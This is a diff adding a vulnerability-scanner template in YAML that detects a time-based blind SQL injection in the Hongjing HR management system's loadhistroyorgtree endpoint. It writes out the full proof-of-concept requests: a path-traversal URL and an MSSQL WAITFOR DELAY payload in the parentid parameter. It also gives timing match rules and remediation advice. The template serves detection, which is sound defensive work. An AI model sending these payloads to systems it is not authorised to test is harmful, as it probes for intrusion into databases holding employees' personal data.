@@ -1,0 +1,81 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1213
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /w_selfservice/oauthservlet/%2e./.%2e/general/inform/org/loadhistroyorgtree?isroot=child&parentid=1%27%3B0--&kind=2&catalog_id=11&issuperuser=111&manageprive=111&action=111&target=
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /w_selfservice/oauthservlet/%2e./.%2e/general/inform/org/loadhistroyorgtree?isroot=child&parentid=1%27%3BWAITFOR+DELAY+%270%3A0%3A5%27--&kind=2&catalog_id=11&issuperuser=111&manageprive=111&action=111&target=
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - tongda
+Tags:
+  - sqli
+  - info-leak
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景人力资源信息管理系统loadhistroyorgtree存在SQL注入漏洞
+    Description: |-
+      宏景人力资源信息管理系统是一款全面覆盖人力资源管理各模块的软件，旨在帮助企事业单位构建高绩效组织，推动组织健康成长，提升组织软实力。系统功能包括人员、组织机构、档案、合同、薪资、保险、绩效、考勤、招聘、培训、干部任免和人事流程等业务的管理，以及人事、绩效、培训、招聘、考勤等业务自助，还具备报表功能和灵活的表格工具，支持集团管控、目标管理、领导决策等应用。宏景人力资源信息管理系统loadhistroyorgtree存在SQL注入漏洞，攻击者可通过该漏洞获取数据库敏感信息。
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MSSQL WAITFOR 延时 5 秒；注入趟耗时 ≥ 基线 + 4000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="宏景 HCM"
+  en:
+    Name: Hongjing SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MSSQL WAITFOR delay of 5 s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Hongjing
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
